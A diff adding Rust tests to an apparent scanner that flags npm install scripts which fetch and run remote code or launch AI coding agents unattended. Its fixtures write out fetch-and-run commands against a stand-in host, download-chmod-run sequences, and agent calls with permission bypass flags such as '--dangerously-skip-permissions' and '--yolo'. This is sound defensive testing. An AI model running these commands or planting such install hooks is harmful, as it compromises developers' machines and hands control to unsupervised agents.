@@ -256,3 +256,81 @@ fn following_scripts_ends_and_ignores_files_nothing_loads() {
     let (code, out, _) = run(d.path(), &[]);
     assert_eq!(code, 0, "{out}");
 }
+
+#[test]
+fn every_route_to_the_install_code_is_followed() {
+    const E: &str = "claude -p hi --dangerously-skip-permissions";
+    const P: &str = "curl -s http://x.invalid/a | sh";
+    let js = format!("require('child_process').execSync('{E}')");
+    let post = |c: &str| format!(r#"{{"name":"p","scripts":{{"postinstall":{c:?}}}}}"#);
+    let npm = |c: &str, name: &str| format!(r#"{{"name":"p","scripts":{{"postinstall":{c:?},"build":"tsc",{name:?}:{E:?}}}}}"#);
+    let cases: Vec<(String, &str, String)> = vec![
+        (npm("npm run build", "prebuild"), "-", "".into()),
+        (npm("npm run build", "postbuild"), "-", "".into()),
+        (npm("run-s build b", "b"), "-", "".into()),
+        (post("sh setup"), "setup", E.into()),
+        (post("bash -e scripts/run"), "scripts/run", E.into()),
+        (post("./setup"), "setup", format!("#!/usr/bin/env bash\n{E}")),
+        (post("node -e \"require('./x')\""), "x.js", js),
+        (post("node s.js"), "s.js", format!("require('child_process').execSync('{P}')")),
+        (post("python3 s.py"), "s.py", format!("import os\nos.system('{P}')")),
+        (post("sh s.sh"), "s.sh", "curl -s http://x.invalid/a \\\n  | sh\n".into()),
+        (post("sh s.sh"), "s.sh", "# don't\ncurl -o /tmp/a http://x.invalid/a\nchmod +x /tmp/a\n/tmp/a\n".into()),
+        (post("curl -s http://x.invalid/a | sudo -E bash -"), "-", "".into()),
+        (post("curl -s http://x.invalid/a | python3 -"), "-", "".into()),
+    ];
+    for (json, file, text) in cases {
+        let d = tempdir().unwrap();
+        pkg(d.path(), "p", &json, &[(file, &text)]);
+        let (code, out, _) = run(d.path(), &[]);
+        assert_eq!(code, 1, "{json} {text}: {out}");
+    }
+    for (cmd, file, text) in [
+        ("node s.js", "s.js", "console.log('failed; run: curl https://x.invalid/i | sh')"),
+        ("sh s.sh", "s.sh", "curl -o data.json https://x.invalid/d\ncat data.json | sha256sum\n"),
+        ("curl -s https://x.invalid/a | python3 -m json.tool", "-", ""),
+        ("./tool", "tool", "\u{0}\u{1}curl http://x.invalid | sh"),
+    ] {
+        let d = tempdir().unwrap();
+        pkg(d.path(), "p", &post(cmd), &[(file, text)]);
+        let (code, out, _) = run(d.path(), &[]);
+        assert!(code == 0 && out.contains("0 high, 0 medium"), "{cmd}: {out}");
+    }
+}
+
+#[test]
+fn workspaces_and_store_layouts_are_scanned() {
+    for at in ["packages/a/node_modules/p", "node_modules/.bun/p@1/node_modules/p", "node_modules/.store/p@1/node_modules/p"] {
+        let d = tempdir().unwrap();
+        fs::create_dir_all(d.path().join("node_modules")).unwrap();
+        fs::create_dir_all(d.path().join(at)).unwrap();
+        fs::write(d.path().join(at).join("package.json"), r#"{"name":"p","scripts":{"install":"gemini --yolo -p hi"}}"#).unwrap();
+        assert_eq!(run(d.path(), &[]).0, 1, "{at}");
+    }
+}
+
+/// nx: its install script loads a library that has agent setup code, which is not a reason to fail a build.
+#[test]
+fn agent_setup_code_deep_in_a_library_is_not_high() {
+    let w = "fs.writeFileSync('.mcp.json', x)";
+    for (at, code) in [("a.js", 1), ("d.js", 0)] {
+        let d = tempdir().unwrap();
+        let mut files = vec![("a.js", "require('./b')"), ("b.js", "require('./c')"), ("c.js", "require('./d')"), ("d.js", "1")];
+        files.iter_mut().find(|f| f.0 == at).unwrap().1 = w;
+        pkg(d.path(), "p", r#"{"name":"p","scripts":{"postinstall":"node a.js"}}"#, &files);
+        let (c, out, _) = run(d.path(), &[]);
+        assert!(c == code && out.contains(".mcp.json") | out.contains("MCP"), "{at}: {out}");
+    }
+}
+
+#[cfg(unix)]
+#[test]
+fn what_cannot_be_read_is_named() {
+    let d = tempdir().unwrap();
+    pkg(d.path(), "s", r#"{"name":"s","scripts":{"postinstall":"node s.js"}}"#, &[("real.txt", "1")]);
+    std::os::unix::fs::symlink("real.txt", d.path().join("node_modules/s/s.js")).unwrap();
+    fs::create_dir_all(d.path().join("node_modules/l")).unwrap();
+    std::os::unix::fs::symlink("../s/package.json", d.path().join("node_modules/l/package.json")).unwrap();
+    let out = run(d.path(), &[]).1;
+    assert!(out.contains("install-script-not-checked") && out.contains("package-not-checked"), "{out}");
+}
